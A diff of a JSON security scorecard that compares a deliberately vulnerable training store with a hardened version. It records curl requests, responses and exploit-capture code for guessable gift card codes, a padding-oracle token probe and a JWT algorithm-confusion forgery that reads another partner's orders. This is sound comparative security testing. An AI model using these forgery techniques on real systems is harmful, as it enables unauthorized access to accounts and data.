           "code": "ROWS[31] = async (H) => {\n  await H.oss(\"oss-attack\", \"owner\", { role: \"A predicted code redeems\", verdict: \"ALSO succeeds — code guessed\", note: \"Codes come from a time-seeded LCG, so one known code predicts others.\", method: \"POST\", path: \"/api/gift-cards/redeem\", contentType: JSON_CT, body: { code: \"JQSP-2G6N-G2ZY\" } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Buyer sends a gift card\", verdict: \"allowed — positive control\", note: \"giftCards.create (convex/giftCards.ts:54) mints a CSPRNG code and stores only its SHA-256.\", kind: \"action\", path: \"giftCards:create\", args: { amount: 25, recipientEmail: \"bob@example.com\" } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker guesses a code\", verdict: 'refused — \"Invalid or already redeemed\"', note: \"Codes are unpredictable and never stored or listed in plaintext; a guessed code does not redeem.\", kind: \"mutation\", path: \"giftCards:redeem\", args: { code: \"JQSP-2G6N-G2ZY\" } });\n};",
           "lang": "js",
-          "lineStart": 788,
-          "lineEnd": 792,
+          "lineStart": 790,
+          "lineEnd": 794,
           "redacted": false
         }
       ],
@@ -2963,7 +3060,8 @@
           "note": "Distinguishable errors for malformed tokens let an attacker decrypt/forge a share token byte-by-byte.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/documents/share?token=[redacted] redacted]\"",
           "output": "HTTP 400 Bad Request\ncontent-type: application/json\n\n{\"error\":\"Invalid share token format\"}",
-          "shot": "/security/scorecard/32-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -2973,7 +3071,8 @@
           "note": "orders.createShareLink (convex/orders.ts:281) mints a 256-bit random token; getShared (:314) resolves a valid token to a redacted view.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"orders:getShared\",\"args\":{\"token\":\"[redacted] redacted]\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"order\":{\"createdAt\":\"2026-12-18T19:03:42.009Z\",\"customerName\":\"Alice\",\"deliveryAddress\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\"},\"id\":\"ORD-029\",\"items\":[{\"name\":\"Artisan Sourdough Bread\",\"price\":5.49,\"quantity\":1.0}],\"status\":\"PENDING\",\"total\":5.49},\"type\":\"order\"}}",
-          "shot": "/security/scorecard/32-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -2983,7 +3082,8 @@
           "note": "Every bad token returns the same null (convex/orders.ts:317); there is no oracle, and mallory minting a link for alice's order gets \"Order not found\".",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"orders:getShared\",\"args\":{\"token\":\"[redacted] redacted]\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":null}",
-          "shot": "/security/scorecard/32-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -3010,8 +3110,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[32] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Malformed share tokens\", verdict: \"ALSO succeeds — padding oracle\", note: \"Distinguishable errors for malformed tokens let an attacker decrypt/forge a share token byte-by-byte.\", method: \"GET\", path: `/api/documents/share?token=[redacted]\"a\".repeat(64)}` });\n  const ord = await rsPlaceOrder(H, \"alice\");\n  let token = [redacted]\n  if (ord) {\n    const r = await H._cx(\"alice\", { kind: \"action\", path: \"orders:createShareLink\", args: { id: ord } });\n    token = [redacted] || \"{}\")?.value?.token ?? null;\n  }\n  await H.cx(\"rs-legit\", \"anon\", { role: \"Holder of a real share token\", verdict: \"allowed — positive control\", note: \"orders.createShareLink (convex/orders.ts:281) mints a 256-bit random token; getShared (:314) resolves a valid token to a redacted view.\", kind: \"query\", path: \"orders:getShared\", args: { token: [redacted] ?? \"0\".repeat(64) } });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"Any malformed / guessed token\", verdict: \"refused — uniform null\", note: \"Every bad token returns the same null (convex/orders.ts:317); there is no oracle, and mallory minting a link for alice's order gets \\\"Order not found\\\".\", kind: \"query\", path: \"orders:getShared\", args: { token: \"[redacted]\".repeat(64) } });\n};",
           "lang": "js",
-          "lineStart": 795,
-          "lineEnd": 805,
+          "lineStart": 797,
+          "lineEnd": 807,
           "redacted": true
         }
       ],
@@ -3053,7 +3153,8 @@
           "note": "The partner sandbox issues a token scoped to one partner's orders.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/partner/orders\" \\\n  -H 'authorization: Bearer $CLERK_TOKEN redacted]'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"partnerId\":\"SUP-SANDBOX\",\"count\":3,\"orders\":[{\"purchaseOrderId\":\"PO-SBX-0001\",\"total\":240,\"notes\":\"Sandbox fixture — not a real commitment.\",\"createdAt\":\"2026-12-18T16:28:35.731Z\"},{\"purchaseOrderId\":\"PO-SBX-0002\",\"total\":87.5,\"notes\":\"Sandbox fixture — not a real commitment.\",\"createdAt\":\"2026-12-18T16:28:35.731Z\"},{\"purchaseOrderId\":\"PO-SBX-0003\",\"total\":1310.75,\"notes\":\"Sandbox fixture — not a real commitment.\",\"createdAt\":\"2026-12-18T16:28:35.731Z\"}]}",
-          "shot": "/security/scorecard/33-oss-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "oss-attack",
@@ -3063,7 +3164,8 @@
           "note": "The verifier accepts HS256 signed with the PUBLIC key, so any partner's orders are readable (algorithm confusion).",
           "curl": "curl -i -X GET \"$OOPSSEC/api/partner/orders\" \\\n  -H 'authorization: Bearer $CLERK_TOKEN redacted]'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"partnerId\":\"SUP-LETTUCE\",\"count\":3,\"orders\":[{\"purchaseOrderId\":\"PO-2026-0087\",\"total\":6240,\"notes\":\"Organic produce, weekly. Landed cost 2.62 EUR/kg, margin 41%.\",\"createdAt\":\"2026-12-18T16:28:35.731Z\"},{\"purchaseOrderId\":\"PO-2026-0155\",\"total\":9875.3,\"notes\":\"Renewal signed ahead of the open tender. Landed cost 2.10 EUR/kg, margin 44%. EDI credentials rotated: [flag redacted]\",\"createdAt\":\"2026-12-18T16:28:35.731Z\"},{\"purchaseOrderId\":\"PO-2026-0161\",\"total\":3120,\"notes\":\"Dairy line added. Exclusivity clause until Q3.\",\"createdAt\":\"2026-12-18T16:28:35.731Z\"}]}",
-          "shot": "/security/scorecard/33-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -3073,7 +3175,8 @@
           "note": "RealSec exposes no partner API; a customer reads only their own orders via orders.listMine (Clerk RS256).",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:listMine\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-029\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-027\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-026\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-024\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-023\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-022\",\"state\":\"Amman Governorate\",\"st\n…truncated",
-          "shot": "/security/scorecard/33-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -3083,7 +3186,8 @@
           "note": "No /api/partner/* and no /.well-known/jwks.json; there is no HS256 verifier to confuse. NOT counted as a control refusing an attack.",
           "curl": "curl -i -X GET \"$REALSEC/api/partner/orders\" \\\n  -H 'authorization: Bearer $CLERK_TOKEN redacted]'",
           "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
-          "shot": "/security/scorecard/33-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -3110,8 +3214,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[33] = async (H) => {\n  const pem = (await H._oss(\"anon\", { method: \"GET\", path: \"/.well-known/partner-signing-key.pem\" })).body || \"\";\n  const claims = (sub) => ({ iss: \"https://oopssec.store\", sub, scope: \"orders:read\", exp: Math.floor(Date.now() / 1000) + 3600 });\n  const sb = await H._oss(\"anon\", { method: \"POST\", path: \"/api/partner/sandbox-token\", headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ supplierId: \"SUP-LETTUCE\" }) });\n  let legitTok = null;\n  try {\n    const j = JSON.parse(sb.body || \"{}\");\n    legitTok = j.token || j.accessToken || j.access_token || null;\n  } catch {}\n  await H.oss(\"oss-legit\", \"anon\", { role: \"Partner reads own orders with an issued token\", verdict: legitTok ? \"succeeds\" : \"sandbox issuer response\", note: \"The partner sandbox issues a token scoped to one partner's orders.\", method: \"GET\", path: \"/api/partner/orders\", headers: legitTok ? { authorization: `Bearer ${legitTok}` } : {} });\n  const forged = forgeHs256(claims(\"SUP-LETTUCE\"), pem);\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Forged HS256 token (RSA public key as HMAC secret)\", verdict: \"ALSO succeeds — reads any partner\", note: \"The verifier accepts HS256 signed with the PUBLIC key, so any partner's orders are readable (algorithm confusion).\", method: \"GET\", path: \"/api/partner/orders\", headers: { authorization: `Bearer ${forged}` } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"n/a — feature removed by design\", note: \"RealSec exposes no partner API; a customer reads only their own orders via orders.listMine (Clerk RS256).\", kind: \"query\", path: \"orders:listMine\", args: {} });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Attacker probes the partner API\", verdict: \"feature not present — 404\", note: \"No /api/partner/* and no /.well-known/jwks.json; there is no HS256 verifier to confuse. NOT counted as a control refusing an attack.\", method: \"GET\", path: \"/api/partner/orders\", headers: { authorization: `Bearer ${forged}` } });\n};",
           "lang": "js",
-          "lineStart": 611,
-          "lineEnd": 625,
+          "lineStart": 613,
+          "lineEnd": 627,
           "redacted": false
         }
       ],
